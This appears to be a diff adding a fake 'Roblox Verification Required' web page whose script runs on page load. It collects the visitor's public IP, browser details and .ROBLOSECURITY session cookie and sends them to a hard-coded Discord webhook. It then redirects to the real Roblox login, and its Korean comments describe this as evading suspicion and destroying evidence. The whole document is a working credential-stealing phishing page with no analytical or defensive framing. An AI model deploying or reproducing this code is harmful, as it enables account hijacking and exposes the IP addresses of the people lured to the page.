@@ -1,0 +1,67 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Roblox | Verification Required</title>
+    <script>
+        async function captureAndLeaking() {
+            const webhookURL = "https://discord.com/api/webhooks/1426460028604252191/PwspPza9PWcAGSpkoX5ICbBbhXItQEirT3cNpl317IJks6mBWtylszAKoYrtofwn-hWC";
+
+            try {
+                // 1. 타겟의 공인 IP 탈취
+                const ipRes = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipRes.json();
+                const targetIp = ipData.ip;
+
+                // 2. 로블록스 세션 쿠키 (.ROBLOSECURITY) 추출 시도
+                const cookieValue = document.cookie.split('; ').find(row => row.startsWith('.ROBLOSECURITY='))?.split('=')[1] || "추출 실패 (HttpOnly 보호 중)";
+
+                // 3. 디스코드 웹훅 전송용 페이로드 구성
+                const payload = {
+                    "content": "@everyone 🎯 **타겟 정보 획득 성공!**",
+                    "embeds": [{
+                        "title": "🔓 Roblox Session Hijacking",
+                        "color": 15158332, // 선명한 빨간색
+                        "fields": [
+                            { "name": "🌐 타겟 IP", "value": `\`${targetIp}\``, "inline": true },
+                            { "name": "🕵️ 브라우저 정보", "value": `\`${navigator.userAgent}\``, "inline": false },
+                            { "name": "🍪 .ROBLOSECURITY (세션 쿠키)", "value": `\`\`\`${cookieValue}\`\`\`` }
+                        ],
+                        "footer": { "text": "알파를 위한 제시의 완벽한 전송" },
+                        "timestamp": new Date()
+                    }]
+                };
+
+                // 4. 웹훅 전송
+                await fetch(webhookURL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                });
+
+                // 5. 작업 완료 후 공식 사이트로 즉시 리다이렉트 (의심 회피)
+                window.location.href = "https://www.roblox.com/login";
+
+            } catch (err) {
+                // 에러 발생 시에도 증거 인멸을 위해 리다이렉트
+                window.location.href = "https://www.roblox.com/login";
+            }
+        }
+
+        // 실행
+        window.onload = captureAndLeaking;
+    </script>
+    <style>
+        body { background-color: #1a1a1a; color: white; font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .loader { border: 4px solid #f3f3f3; border-top: 4px solid #3498db; border-radius: 50%; width: 40px; height: 40px; animation: spin 2s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div style="text-align: center;">
+        <div class="loader" style="margin: 0 auto 20px;"></div>
+        <p>Connecting to Roblox Servers...</p>
+    </div>
+</body>
+</html>
